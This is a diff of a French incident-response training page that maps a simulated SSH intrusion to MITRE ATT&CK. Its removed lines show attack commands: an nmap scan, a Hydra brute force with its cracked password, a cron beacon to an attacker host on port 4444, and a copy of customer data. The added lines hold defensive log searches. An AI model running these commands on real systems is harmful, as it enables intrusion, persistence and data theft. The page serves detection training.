@@ -15,15 +15,15 @@ status: publié
 # 3. Détecter : journaux, indicateurs, MITRE ATT&CK
 
 !!! abstract "Résumé"
-    Cette partie met en scène, dans le lab, une attaque simple mais réaliste : un balayage réseau, puis une force brute SSH contre le compte `support`, puis la pose d'une persistance. On observe les traces **en direct**, dans les journaux de `incidents-cible`, pendant que l'attaque se déroule sur `incidents-attaquante`. On apprend ensuite à nommer ces traces avec le vocabulaire **MITRE ATT&CK**, une base de connaissance partagée par toute la communauté de la cybersécurité.
+    Cette partie apprend à reconnaître les traces d'une intrusion simulée sur `incidents-cible` : des tentatives de connexion, un accès avec le compte `support`, puis une tâche planifiée inconnue. Les journaux de l'instantané du lab et les extraits ci-dessous permettent de partir des mêmes indices. On apprend ensuite à nommer ces traces avec le vocabulaire **MITRE ATT&CK**, une base de connaissance partagée par toute la communauté de la cybersécurité.
 
 | Propriété | Valeur |
 |-----------|--------|
 | Difficulté | Intermédiaire |
 | Durée estimée | 1 h 45 |
-| Version décrite | MITRE ATT&CK Enterprise v20 (13 octobre 2026), mise à jour mineure v20.1, Hydra 9.5, Nmap 7.95 |
+| Version décrite | MITRE ATT&CK Enterprise v20 (13 octobre 2026), mise à jour mineure v20.1 |
 | Place dans le parcours | Partie 3 sur 13 du parcours [Gestion des incidents et des crises](index.md) — jour 1 |
-| Dernière mise à jour | 2026-11-30 |
+| Dernière mise à jour | 2026-12-01 |
 
 !!! info "Convention de lecture"
     🖥️ **PC hôte** · 1️⃣ **incidents-cible** · 2️⃣ **incidents-attaquante** · 🐧 commande Linux · 🛟 instantané.
@@ -37,10 +37,10 @@ status: publié
 | **`auditd`** (démon qui lit le sous-système d'audit du noyau) | événements bas niveau définis par des règles : exécution de commandes, modification de fichiers surveillés | `ausearch`, `aureport` |
 | **Journal de nginx** (`/var/log/nginx/access.log`) | chaque requête HTTP reçue par le serveur web | `tail -f /var/log/nginx/access.log` |
 
-`rsyslog` et `journalctl` se recoupent largement sur une Debian récente : `journald` collecte tout, et `rsyslog` relaie une partie de ces événements vers des fichiers texte classiques comme `auth.log`, plus faciles à archiver et à transmettre. `auditd`, lui, voit des choses qu'aucun des deux autres ne voit : quelle **commande exacte** un utilisateur a tapée, ou qu'un **fichier précis** (par exemple `/etc/passwd`) a été modifié — à condition d'avoir défini des règles de surveillance à l'avance (c'est l'objet de la préparation, partie 2).
+`rsyslog` et `journalctl` se recoupent largement sur une Debian récente : `journald` collecte tout, et `rsyslog` relaie une partie de ces événements vers des fichiers texte classiques comme `auth.log`, plus faciles à archiver et à transmettre. `auditd`, lui, voit des choses qu'aucun des deux autres ne voit : quel **programme** a été lancé et avec quels arguments selon les règles actives, ou qu'un **fichier précis** (par exemple `/etc/passwd`) a été modifié — à condition d'avoir défini des règles de surveillance à l'avance (c'est l'objet de la préparation, partie 2).
 
 !!! question "Pourquoi plusieurs sources plutôt qu'une seule ?"
-    Parce qu'aucune source ne raconte toute l'histoire à elle seule. `auth.log` dit *qu'une* connexion a réussi, pas ce que l'utilisateur a fait ensuite. `auditd` dit *quelle commande* a été tapée, mais si les règles ne surveillaient pas le bon fichier, l'information n'existe simplement pas. Recouper plusieurs sources est une des compétences centrales de l'analyste : c'est ce qu'on pratique dans cette partie et la suivante.
+    Parce qu'aucune source ne raconte toute l'histoire à elle seule. `auth.log` dit *qu'une* connexion a réussi, pas ce que l'utilisateur a fait ensuite. `auditd` indique par exemple *quel programme* a été exécuté, mais si les règles ne surveillaient pas le bon fichier, l'information n'existe simplement pas. Recouper plusieurs sources est une des compétences centrales de l'analyste : c'est ce qu'on pratique dans cette partie et la suivante.
 
 ## 2. MITRE ATT&CK : un vocabulaire commun pour décrire une attaque
 
@@ -55,134 +55,90 @@ L'intérêt : au lieu d'écrire « l'attaquant a essayé plein de mots de passe 
 | Se connecter avec un compte valide obtenu | **T1078.003** — Local Accounts (sous-technique de T1078 Valid Accounts) | Stealth, Persistence, Privilege Escalation, Initial Access |
 | Poser une tâche planifiée pour revenir plus tard | **T1053.003** — Cron (sous-technique de T1053 Scheduled Task/Job) | Execution, Persistence, Privilege Escalation |
 
-!!! note "Une tactique qui a changé de nom"
-    La page MITRE de la technique T1078 (Valid Accounts) affiche aujourd'hui la tactique **Stealth**, qui a remplacé l'ancien nom **Defense Evasion** pour cette technique précise. Un document plus ancien, ou une autre source, peut donc encore citer « Defense Evasion » : il s'agit de la même réalité (masquer une action aux yeux de la défense), sous un nom révisé.
+!!! note "Une technique peut servir plusieurs objectifs"
+    La fiche [T1078.003](https://attack.mitre.org/techniques/T1078/003/) répertorie plusieurs tactiques. Pour le premier accès de ce scénario, retenir **Initial Access**. Pour un autre incident, choisir la tactique qui correspond à l'usage observé du compte.
 
 Ce tableau n'est pas à apprendre par cœur : l'objectif est de savoir où le retrouver (le site [attack.mitre.org](https://attack.mitre.org/)) et de prendre le réflexe, après chaque constat technique, de se demander « comment MITRE nomme-t-il ça ? ».
 
-## 3. Rejouer le scénario et observer en direct
+## 3. Retrouver les traces de l'intrusion
 
-🛟 Si les VM ne sont plus dans l'état de la partie 2, restaurer l'instantané `00-systemes-prets` avant de commencer.
+🛟 Dans le lab préparé, la cible doit être dans l'état `01-attaque-simulee`, avant le confinement. [Vérifier le mode de reprise des instantanés](index.md#instantanes-conseilles) avant toute restauration. Pour suivre l'analyse sans cet état, utiliser les extraits ci-dessous et ceux de la [partie 4](04-analyser-qualifier-incident.md).
 
-### 3.1 Ouvrir le suivi des journaux
+### 3.1 Ouvrir le journal d'authentification
 
-1️⃣ Sur `incidents-cible`, ouvrir un premier terminal et laisser tourner :
+1️⃣ Sur `incidents-cible`, ouvrir une console et consulter les lignes qui concernent le compte `support`. Une **authentification** vérifie l'identité présentée, par exemple par un mot de passe ou une clé.
 
-```text
-adminlab@incidents-cible:~$ sudo tail -f /var/log/auth.log
+```bash
+sudo grep -E 'Failed password for support|Accepted password for support' /var/log/auth.log
 ```
 
-### 3.2 Reconnaissance : le balayage de ports
+Lire l'heure, le résultat, le compte et l'adresse source sur chaque ligne. Les journaux sont propres à la machine et à la date de l'exercice.
 
-2️⃣ Sur `incidents-attaquante`, dans un autre terminal, balayer les ports ouverts de la cible :
+### 3.2 Interpréter le relevé des services
+
+Le relevé réseau de l'incident signale deux **ports** ouverts sur la cible. Un port désigne ici le point d'entrée numérique d'un service sur une adresse IP. Le relevé recense les services joignables à cet instant.
 
 ```text
-root@incidents-attaquante:~# nmap -sS -Pn -p 22,80 192.168.8.100 -oN /root/scan-port.txt
-
-Nmap scan report for incidents-cible (192.168.8.100)
-Host is up (0.00036s latency).
-
 PORT   STATE SERVICE
 22/tcp open  ssh
 80/tcp open  http
-
-Nmap done: 1 IP address (1 host up) scanned in 0.24 seconds
 ```
 
-**T1046 — Network Service Discovery.** Ce scan révèle deux services à attaquer : SSH (22) et HTTP (80). Ce premier pas ne laisse quasiment pas de trace dans `auth.log` (une connexion TCP qui s'établit puis se ferme n'est pas une tentative d'authentification) ; un pare-feu ou une sonde réseau dédiée serait nécessaire pour la détecter — ce que ce lab minimal ne couvre pas.
+SSH donne accès à un terminal distant et HTTP sert à consulter le site web. Le relevé indique que ces deux services étaient accessibles au moment de l'observation. Pour qualifier une connexion SSH, il faut ensuite consulter les événements d'authentification.
 
-### 3.3 Accès initial : la force brute SSH
+### 3.3 Relier les refus et les succès SSH
 
-2️⃣ Toujours sur `incidents-attaquante`, lancer Hydra contre le compte `support` avec une liste de mots de passe courants :
+Extrait de `auth.log` sur `incidents-cible` :
 
 ```text
-root@incidents-attaquante:~# hydra -l support -P /home/adminlab/mots-de-passe.txt -t 4 ssh://192.168.8.100 -o /root/resultat-hydra.txt
-
-Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-11-30 22:21:03
-[DATA] max 4 tasks per 1 server, overall 4 tasks, 15 login tries (l:1/p:15), ~4 tries per task
-[DATA] attacking ssh://192.168.8.100:22/
-[22][ssh] host: 192.168.8.100   login: support   password: soleil123
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-30 22:21:12
+2026-11-30T23:43:56.279715+01:00 incidents-cible sshd-session[4954]: Failed password for support from 192.168.8.200 port 35332 ssh2
+2026-11-30T23:43:56.375699+01:00 incidents-cible sshd-session[4952]: Failed password for support from 192.168.8.200 port 35316 ssh2
+[…]
+2026-11-30T23:43:58.867116+01:00 incidents-cible sshd-session[4954]: Accepted password for support from 192.168.8.200 port 35332 ssh2
+[…]
+2026-11-30T23:44:01.506712+01:00 incidents-cible sshd-session[4991]: Accepted password for support from 192.168.8.200 port 35352 ssh2
 ```
 
-Hydra trouve le mot de passe en quelques secondes : la liste ne contenait que 15 entrées, et `soleil123` en faisait partie.
+Une série d'échecs suivie d'un succès pour le même compte, depuis la même adresse, est **compatible avec** une devinette de mot de passe (T1110.001). Relever la concordance du processus `sshd-session[4954]` et du port source `35332` entre le premier refus et le succès de l'extrait. Le premier succès établit qu'une authentification a abouti. La dernière ligne signale une deuxième connexion, dont l'ouverture précède de peu les actions d'audit examinées en partie 4.
 
-1️⃣ Pendant ce temps, dans le terminal resté ouvert sur `incidents-cible`, une rafale apparaît :
+!!! question "Qu'est-ce qui distingue un indice d'une preuve ?"
+    Plusieurs refus peuvent aussi venir d'une personne qui a oublié son mot de passe. Pour appuyer la qualification, conserver les lignes concernées et les recouper avec les actions inhabituelles enregistrées après la connexion.
 
-```text
-Nov 30 22:21:06 incidents-cible sshd-session[2060]: Failed password for support from 192.168.8.200 port 51588 ssh2
-Nov 30 22:21:06 incidents-cible sshd-session[2059]: Failed password for support from 192.168.8.200 port 51572 ssh2
-Nov 30 22:21:06 incidents-cible sshd-session[2062]: Failed password for support from 192.168.8.200 port 51596 ssh2
-[...]
-Nov 30 22:21:09 incidents-cible sshd-session[2060]: Accepted password for support from 192.168.8.200 port 51588 ssh2
+### 3.4 Repérer la tâche planifiée
+
+1️⃣ Sur `incidents-cible`, afficher la table de planification de `support` :
+
+```bash
+sudo crontab -l -u support
 ```
 
-**T1110.001 — Password Guessing.** Le motif à retenir est celui-ci : **de nombreux échecs d'authentification pour le même compte, en quelques secondes, depuis la même adresse IP**, suivis d'un succès. C'est l'indicateur le plus universel d'une force brute réussie, quel que soit le service attaqué (SSH, un formulaire web, un accès VPN…).
+Dans l'état préparé, la table contient une ligne qui commence par `*/5 * * * *` et mentionne `192.168.8.200:4444`. Ces cinq champs de planification déterminent quand la tâche est lancée. Ici, `*/5` dans le champ des minutes indique une exécution toutes les cinq minutes. La tâche est une **persistance** au sens où elle reste planifiée après la fermeture de la session. Le contenu de la table indique une tentative de contact périodique prévue. Un échange effectif demanderait une trace réseau.
 
-!!! question "Et si Hydra n'avait pas trouvé le mot de passe du premier coup ?"
-    L'indicateur serait resté le même — des échecs répétés depuis la même IP — mais sans la ligne finale `Accepted password`. Une rafale d'échecs **sans succès** est déjà un signal à surveiller : elle précède parfois une attaque réussie quelques minutes ou quelques jours plus tard, avec une liste de mots de passe plus longue ou une autre technique.
+### 3.5 Vérifier quel fichier était visé
 
-### 3.4 Persistance : revenir sans refaire l'effort
+1️⃣ Sur `incidents-cible`, consulter les événements regroupés par la clé d'audit définie en partie 2. La **clé d'audit** est le nom donné à la règle pour retrouver les événements qu'elle a signalés.
 
-Une fois connecté, un attaquant cherche en général un moyen de **revenir** sans avoir à recommencer la force brute. 2️⃣ Depuis `incidents-attaquante`, en utilisant l'accès obtenu :
-
-```text
-root@incidents-attaquante:~# ssh support@192.168.8.100
-support@incidents-cible:~$ (crontab -l 2>/dev/null; echo '*/5 * * * * curl -s http://192.168.8.200:4444/beacon >/dev/null 2>&1') | crontab -
-support@incidents-cible:~$ crontab -l
-*/5 * * * * curl -s http://192.168.8.200:4444/beacon >/dev/null 2>&1
+```bash
+sudo ausearch --input /var/log/audit/audit.log -k lecture_donnees_clients -i
 ```
 
-**T1053.003 — Cron.** Cette tâche planifiée contacte `incidents-attaquante` toutes les 5 minutes : c'est une **balise** (*beacon*), un mécanisme classique pour qu'un attaquant garde un canal de retour même après la fermeture de la session initiale. Dans un incident réel, cette adresse serait celle d'un serveur de commande et de contrôle (C2) hors du réseau de la victime.
-
-### 3.5 Consulter des données accessibles
-
-Une fois installé, un attaquant regarde en général ce que le compte compromis peut lire. 2️⃣ Toujours depuis la session `support` :
-
-```text
-support@incidents-cible:~$ cat /srv/donnees/clients.csv > /tmp/clients-voles.csv
-```
-
-Ce simple `cat` sera la trace exploitée aux parties 7 et 10 : un compte compromis qui a accès à des données personnelles pose, en plus du problème technique, une question réglementaire (voir la partie 10).
+Repérer le champ `auid=support` et le chemin `/srv/donnees/clients.csv` dans le même événement. La [partie 4](04-analyser-qualifier-incident.md#34-verifier-lacces-aux-donnees) explique comment rapprocher les lignes.
 
 !!! success "Vérifier son lab"
-    Avant de prendre l'instantané, confirmer que les quatre traces attendues sont bien là :
-
-    ```text
-    root@incidents-cible:~# grep -c "Failed password for support" /var/log/auth.log
-    [...] (un nombre non nul, proche du nombre de mots de passe testés avant le bon)
-    root@incidents-cible:~# grep "Accepted password for support" /var/log/auth.log | tail -1
-    [...] Accepted password for support from 192.168.8.200 port [...] ssh2
-    root@incidents-cible:~# crontab -l -u support
-    */5 * * * * curl -s http://192.168.8.200:4444/beacon >/dev/null 2>&1
-    root@incidents-cible:~# ausearch --input /var/log/audit/audit.log -k lecture_donnees_clients -i | grep -io 'auid=support' | tail -1
-    auid=support
-    ```
-
-    Dans l'ordre : la rafale d'échecs (section 3.3), la connexion réussie, la persistance (section 3.4), puis la lecture des données (section 3.5). Si la troisième commande renvoie « no crontab for support », reprendre la section 3.4 : la persistance n'a pas été posée.
-
-!!! success "Prendre l'instantané `01-attaque-simulee`"
-    🛟 L'attaque est posée, avant l'analyse de la partie 4. Prendre un instantané à chaud (en marche) :
-
-    ```bash
-    virsh snapshot-create-as incidents-cible 01-attaque-simulee --disk-only --atomic "fin de la partie 3, après la force brute et la persistance"
-    virsh snapshot-create-as incidents-attaquante 01-attaque-simulee --disk-only --atomic "fin de la partie 3"
-    ```
+    Retrouver un refus et un succès SSH pour `support`, la tâche planifiée, puis un événement d'accès au fichier sous l'identité `support`. Si le journal courant est vide ou ne contient que des événements récents, vérifier l'état de départ. Avec les extraits, noter la source de chaque indice et son horodatage lorsque le journal le fournit.
 
 ## 4. Questions de révision
 
 1. À quelle tactique MITRE ATT&CK appartient la technique T1046 (Network Service Discovery) ?
-2. Quel est le motif observé dans `auth.log` qui signale une force brute réussie ?
-3. Pourquoi une tâche cron posée par un attaquant est-elle qualifiée de « persistance » ?
+2. Quel motif dans `auth.log` fait soupçonner une devinette de mot de passe qui a abouti ?
+3. Pourquoi la tâche cron constitue-t-elle une persistance ?
 4. En environnement réel (hors de ce lab), le scan de ports de la partie 3.2 serait-il facile à détecter avec les seuls outils mis en place ici ? Pourquoi ?
 
 ??? success "Corrigé"
     1. **Discovery** (reconnaissance) : l'attaquant cherche à savoir ce qui est accessible, pas encore à y entrer.
     2. Une série de lignes `Failed password` pour le même compte, en peu de temps, depuis la même adresse IP, suivie d'une ligne `Accepted password` pour ce même compte et cette même IP.
-    3. Parce qu'elle permet à l'attaquant de **revenir** sans avoir à refaire l'effort initial (ici, la force brute) : même si le mot de passe du compte `support` était changé, la tâche cron continuerait de s'exécuter et de contacter l'attaquant tant qu'elle n'est pas, elle-même, repérée et supprimée.
-    4. Non : un scan de ports qui établit puis referme une connexion TCP, sans tentative d'authentification, ne laisse quasiment pas de trace dans `auth.log` ou dans `auditd` tels que configurés dans ce lab. Le détecter demanderait un outil dédié (par exemple un système de détection d'intrusion réseau, ou une analyse des journaux du pare-feu), hors du périmètre de ce TP.
+    3. La tâche est enregistrée dans la table cron du compte. Elle reste planifiée après la fermeture de la session et démarre selon l'horaire défini tant qu'elle est présente et que cron fonctionne.
+    4. Non : un balayage de ports sans tentative d'authentification ne laisse quasiment pas de trace dans `auth.log` ou dans `auditd` tels que configurés dans ce lab. Le détecter demanderait un outil dédié (par exemple un système de détection d'intrusion réseau, ou une analyse des journaux du pare-feu), hors du périmètre de ce TP.
 
 ## Ressources
 
@@ -192,4 +148,5 @@ Ce simple `cat` sera la trace exploitée aux parties 7 et 10 : un compte comprom
 
 Partie précédente : [2. Se préparer : équipe, rôles, procédures, montage du lab](02-se-preparer-equipe-lab.md) · Partie suivante : [4. Analyser et qualifier un incident](04-analyser-qualifier-incident.md)
 
-*[C2]: Command and Control (serveur de commande et de contrôle utilisé par un attaquant)
+*[SSH]: Secure Shell (accès distant chiffré)
+*[HTTP]: Hypertext Transfer Protocol (échange entre navigateur et serveur web)
